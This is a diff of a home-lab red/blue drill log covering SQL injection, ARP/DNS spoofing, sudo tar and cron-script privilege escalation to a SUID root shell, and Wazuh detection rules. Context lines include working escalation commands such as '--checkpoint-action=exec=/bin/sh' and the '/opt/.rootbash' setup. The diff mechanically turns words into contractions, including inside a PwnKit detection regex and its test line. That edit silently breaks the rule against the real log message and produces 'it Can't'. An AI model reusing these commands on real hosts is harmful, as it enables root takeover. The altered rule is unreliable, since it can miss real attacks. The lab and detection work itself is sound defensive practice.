@@ -49,7 +49,7 @@ curl -s -G "http://10.70.0.10:8000/search" --data-urlencode "q=zzz UNION SELECT 
 **Blue-side catch:** Wazuh rule **31103 "SQL injection attempt"** (level 7), via the
 portal access log (`/var/log/wellportal/access.log`, apache format) watched by the
 `srv` agent. **Gap:** GET `/search` is caught (payload in the URL); POST `/login`
-is not (payload in the body), needs a WAF. **Real fix:** parameterized queries.
+isn't (payload in the body), needs a WAF. **Real fix:** parameterized queries.
 
 ---
 
@@ -100,7 +100,7 @@ per-source connection rate so a flood *alerts*, instead of only being absorbed.
 
 ## Drill 3: Man-in-the-Middle: ARP + DNS Spoofing  (status: COMPLETE 2026-12-06)
 **Tool:** bettercap   **Targets:** ws (10.60.0.20) and the ENT gateway (10.60.0.1), all on ENT/VMnet3
-**NOTE:** L2 attack: only works inside one broadcast domain. Kali can MITM the ENT LAN; it CANNOT
+**NOTE:** L2 attack: only works inside one broadcast domain. Kali can MITM the ENT LAN; it Can't
 reach the Command Center/fleet (behind OT-R1, and WireGuard-encrypted). This is the enterprise-side drill.
 
 ```bash
@@ -300,7 +300,7 @@ sudo journalctl -u dovecot | grep -iE 'Login: user=<keith>' | tail
 # GOTCHAS (both cost time):
 #   * <srcip>!IP</srcip> negation is BROKEN in 4.14 -- it MATCHES the IP instead of excluding it
 #     (fires on legit logins, misses the attacker). Use <match negate="yes">rip=...</match> instead.
-#   * dstuser is a reserved static field -> cannot use <field name="dstuser"> or a bare <dstuser> tag.
+#   * dstuser is a reserved static field -> can't use <field name="dstuser"> or a bare <dstuser> tag.
 # TEST BOTH directions (the decoder gives srcip=.50/.20; 9701 is the parent auth-success rule):
 echo 'Dec 8 00:00 srv dovecot[1]: imap-login: Login: user=<keith>, method=PLAIN, rip=10.60.0.50, lip=10.70.0.10, TLS' | sudo /var/ossec/bin/wazuh-logtest  # -> 100420 level 10
 echo 'Dec 8 00:00 srv dovecot[1]: imap-login: Login: user=<keith>, method=PLAIN, rip=10.60.0.20, lip=10.70.0.10, TLS' | sudo /var/ossec/bin/wazuh-logtest  # -> 9701  level 3
@@ -332,7 +332,7 @@ sudo grep 'checkpoint-action' /var/log/secure | tail
 #   keith : ... USER=root ; COMMAND=/usr/bin/tar ... --checkpoint-action=exec=/bin/sh   <-- the fingerprint
 
 # --- D. Blue: make sure the agent reads the sudo log, then the rule ---
-# ws AGENT -- add /var/log/secure as its OWN block (do NOT blanket-sed </ossec_config> on a multi-block config):
+# ws AGENT -- add /var/log/secure as its OWN block (don't blanket-sed </ossec_config> on a multi-block config):
 #   <ossec_config>
 #     <localfile><log_format>syslog</log_format><location>/var/log/secure</location></localfile>
 #   </ossec_config>
@@ -407,7 +407,7 @@ echo 'cp /bin/bash /opt/.rootbash && chmod 4755 /opt/.rootbash' >> /opt/maint/cl
 #      Land it on the root fs (/opt) instead. Hit this live -> good story.
 # wait one timer tick (<=2 min), then:
 ls -l /opt/.rootbash                      # -rwsr-xr-x root root
-/opt/.rootbash -p ; id                    # euid=0(root)   (-p = do NOT drop privileges)
+/opt/.rootbash -p ; id                    # euid=0(root)   (-p = don't drop privileges)
 
 # --- C. Blue: realtime FIM on the root-run script ---
 # ws AGENT -- inside <syscheck> in /var/ossec/etc/ossec.conf (anchored 'a\' insert, never blanket-sed):
@@ -451,7 +451,7 @@ sudo rm -f /opt/.rootbash /tmp/rootbash
 rpm -q polkit                      # polkit-127-5.fc45  (CVE-2021-4034 fixed in 0.120 -> not vulnerable)
 dnf --showduplicates list polkit   # only 127-5 offered; no vulnerable RPM installable on FC45
 
-# --- B. Sensor note: auditd did NOT capture execve on this host ---
+# --- B. Sensor note: auditd didn't capture execve on this host ---
 # Tried path+perm, -w -p x, and -S execve -F exe= (b64+b32). All LOADED (auditctl -l) but produced
 # ZERO SYSCALL records (ausearch -k pwnkit / -c pkexec empty). auditctl -s: enabled 1, failure 1,
 # backlog_limit 64 -> host not booted audit=1. LESSON: verify the event lands before writing rules.
@@ -480,7 +480,7 @@ sudo systemctl restart wazuh-agent
 #     </rule>
 #     <rule id="100531" level="12">
 #       <program_name>pkexec</program_name>
-#       <match type="pcre2">variable was not found the /etc/shells|contains suspicious content|GCONV_PATH</match>
+#       <match type="pcre2">variable wasn't found the /etc/shells|contains suspicious content|GCONV_PATH</match>
 #       <description>Possible PwnKit (CVE-2021-4034) exploitation attempt against pkexec</description>
 #       <mitre><id>T1068</id></mitre>
 #     </rule>
@@ -492,7 +492,7 @@ sudo systemctl restart wazuh-manager
 sudo grep "Rule: 100530" /var/ossec/logs/alerts/alerts.log | tail
 # 100531 via logtest (documented PwnKit signature, no exploit run):
 #   sudo /var/ossec/bin/wazuh-logtest
-#   paste: Jan 26 00:00:00 fedora pkexec[12345]: The value for the SHELL variable was not found the /etc/shells file
+#   paste: Jan 26 00:00:00 fedora pkexec[12345]: The value for the SHELL variable wasn't found the /etc/shells file
 #   -> fires 100531 (level 12, T1068)
 
 # --- E. Honest caveat ---
@@ -502,4 +502,4 @@ sudo grep "Rule: 100530" /var/ossec/logs/alerts/alerts.log | tail
 
 ---
 
-_(The OT-side drills get their own sections here as they are run.)_
+_(The OT-side drills get their own sections here as they're run.)_
